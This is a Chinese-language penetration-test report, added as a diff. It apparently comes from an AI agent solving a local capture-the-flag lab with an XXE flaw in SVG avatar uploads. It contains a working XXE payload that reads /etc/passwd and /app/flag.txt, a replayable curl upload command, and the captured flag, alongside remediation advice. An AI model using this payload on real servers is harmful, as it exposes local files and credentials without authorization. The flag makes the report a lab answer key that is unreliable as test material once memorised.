@@ -1,0 +1,125 @@
+# SVG 头像上传 XXE 渗透测试执行报告
+
+## 1. 任务概述
+
+### 1.1 用户原始需求
+
+- 目标地址：http://127.0.0.1:32866/
+- 题面提示：以 SVG 格式上传头像且服务端未做过滤，允许攻击者实施 XXE 攻击。
+- 任务目标：对该目标进行渗透测试，利用 SVG 头像上传的 XXE 漏洞读取服务器本地文件，最终获取 flag 原文，并完成漏洞证据留档。
+- 交付标准：通过 XXE 成功读取 flag 原文，漏洞与完整请求/响应证据均已上报留档。
+
+### 1.2 执行计划
+
+按任务树 (request_plan_and_execution) 生成的计划分四个子任务推进：
+
+1. 补齐站点结构侦查与上传入口定位 (1-1)
+2. 注册登录并获取认证态 (1-2)
+3. 构造 SVG XXE payload 并验证外部实体注入 (1-3)
+4. XXE 漏洞结论整理与 RISK 记录输出 (1-4)
+
+## 2. 各子任务执行过程与结果
+
+### 2.1 子任务 1-1：站点结构侦查与上传入口定位
+
+**执行过程：**
+
+- 使用 simple_crawler 爬取目标站点，仅根页面 GET http://127.0.0.1:32866/ 返回 HTTP/1.1 200 OK；发现 1 个 Pending URL，实为 bootstrap CDN 静态资源，不属于测试范围。
+- 读取爬虫留档日志 /home/djx/yakit-projects/temp/crawler-result-2797754022.txt (713 字节)，日志仅含摘要，无 HTML 内容。
+- 使用 do_http_request 直接 GET 首页，获取完整 HTML 源码 (响应原文留档：/home/djx/yakit-projects/temp/http-response-975313909.txt)。
+
+**关键发现：**
+
+- 服务器：uvicorn；页面：Edit Profile。
+- 上传表单匿名直开，无登录/注册环节：`POST /`，multipart/form-data。
+- 表单字段：name、surname、address、image (file，标注 Profile Image (SVG))。
+- HTML 注释中存在被注释的 `/hint` 链接。
+
+**结论：** 上传入口完全明确，可直接进入 payload 构造阶段，子任务 1-2 前提被证伪。
+
+### 2.2 子任务 1-2：注册登录并获取认证态
+
+**结论：前提证伪，无需执行。**
+
+- 目标站点无登录/注册端点，上传表单直接匿名暴露在根路径，无需 cookie/token 认证态。
+- 该子任务以否定结论收口；后续 payload 上传直接匿名 POST / 执行。
+
+### 2.3 子任务 1-3：构造 SVG XXE payload 并验证外部实体注入
+
+**执行过程 (bash + curl 完成 payload 落盘与上传)：**
+
+1. 构造正向 payload (xxe_forward.svg)：
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="200" height="200">
+<text x="10" y="40">&xxe;</text>
+</svg>
+```
+
+2. 构造对照 payload (xxe_control.svg)：不含 DOCTYPE/实体的同构 SVG，text 内容为 benign。
+3. 上传命令 (可重放)：
+
+```bash
+curl -s -X POST http://127.0.0.1:32866/ \
+  -F "name=a" -F "surname=b" -F "address=c" \
+  -F "image=@xxe_forward.svg;type=image/svg+xml"
+```
+
+4. 访问 HTML 注释中的隐藏链接 /hint，返回应用目录列表 (Directory Listing)，确认 flag.txt 位于应用目录。
+
+**正向验证结果 (XXE 确认)：**
+
+- POST / 响应 HTTP/1.1 200 OK，Current Image 渲染区直接回显 /etc/passwd 全文 (19 行，root:x:0:0:root:/root:/bin/bash 等)，证明服务端 XML 解析器未禁用 DTD 外部实体且回显可达。
+
+**对照验证结果：**
+
+- 无 DOCTYPE 的同构 SVG 上传后渲染区仅显示 benign，排除模板误报，确认直接回显通道真实可用。
+
+**flag 定位与读取：**
+
+- 将实体改为 `file:///app/flag.txt` (xxe_flag.svg) 再次上传，响应 Current Image 区直接回显 flag 原文：
+
+```
+flag{c86ecb0c-4b5c-4151-8fd7-344a76f5cd8f}
+```
+
+### 2.4 子任务 1-4：漏洞结论整理与 RISK 记录输出
+
+**执行过程：**
+
+- 使用 cybersecurity-risk 工具上报漏洞。首次调用因缺少 summary 字段被参数验证拒绝；补齐 summary 后重发成功，输出记录：`[risk][HIGH] XXE in SVG Profile Image Upload | URL: http://127.0.0.1:32866/ | Type: xxe`。
+
+**记录字段要点：**
+
+- target：http://127.0.0.1:32866/ (POST /，multipart，image 字段)
+- 风险类型：xxe；严重度：high
+- payload：DOCTYPE + SYSTEM 实体指向 file:///app/flag.txt 的 SVG 原文
+- 完整可重放请求与响应原文
+- 被证伪假设记录：原假设需注册登录获取认证态，实测上传匿名直开；直接回显通道可用，未启用报错回显/带外替代通道
+- 修复建议：禁用 DTD 与外部实体 (defusedxml 等)、拒绝包含 DOCTYPE 的上传文档、解析进程降权并限制 file:// 协议
+
+**留档文件：**
+
+- payload 文件：/home/djx/yakit-projects/aispace/6204_session_20261212_a94e4/ 下 xxe_forward.svg、xxe_control.svg、xxe_flag.svg
+- 各子任务执行留档：task_1-1-1 / task_1-2 / task_1-3 / task_1-4 目录下的 result_summary、timeline_diff 与 tool_calls 明细文件
+
+## 3. 执行统计
+
+| 项目 | 结果 |
+| --- | --- |
+| 站点侦查 | 完成，上传入口定位明确 |
+| 认证态需求 | 否定 (无需认证，匿名可上传) |
+| XXE 验证 | 正向与对照验证均通过，漏洞确认 |
+| flag 获取 | 成功：flag{c86ecb0c-4b5c-4151-8fd7-344a76f5cd8f} |
+| 漏洞留档 | 已通过 cybersecurity-risk 落库 (HIGH / xxe) |
+| 工具调用 | 各子任务共 6 次成功，2 次参数验证失败后重试成功 |
+
+## 4. 结论
+
+本次渗透测试在授权靶场环境下完整达成目标：
+
+1. 目标 http://127.0.0.1:32866/ 的头像上传功能 (POST /，multipart，image 字段) 对 SVG 文件直接进行 XML 解析且未禁用 DTD 外部实体，构成高危 XXE 漏洞，攻击者可读取服务器任意可读文件并经页面 Current Image 渲染区直接回显。
+2. 通过 XXE 读取 /etc/passwd 完成正向验证，通过无实体对照 SVG 排除误报，经 /hint 端点定位 /app/flag.txt 后成功读取 flag 原文：flag{c86ecb0c-4b5c-4151-8fd7-344a76f5cd8f}。
+3. 漏洞已按即时上报要求通过 cybersecurity-risk 工具以 HIGH 级别落库，包含完整 payload 原文、可重放请求/响应与修复建议；全部证据文件已留档于工作区，交付标准全部满足，无遗留事项。
